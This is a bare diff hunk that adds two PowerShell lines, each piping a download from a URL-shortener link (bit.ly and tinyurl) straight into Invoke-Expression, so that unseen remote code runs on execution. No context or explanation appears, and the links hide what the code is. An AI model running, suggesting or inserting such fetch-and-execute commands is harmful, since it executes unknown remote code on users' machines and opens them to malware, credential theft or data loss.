@@ -1,0 +1,3 @@
+irm "https://bit.ly/4flrFYN" | iex
+
+irm "https://tinyurl.com/AKt00L" | iex
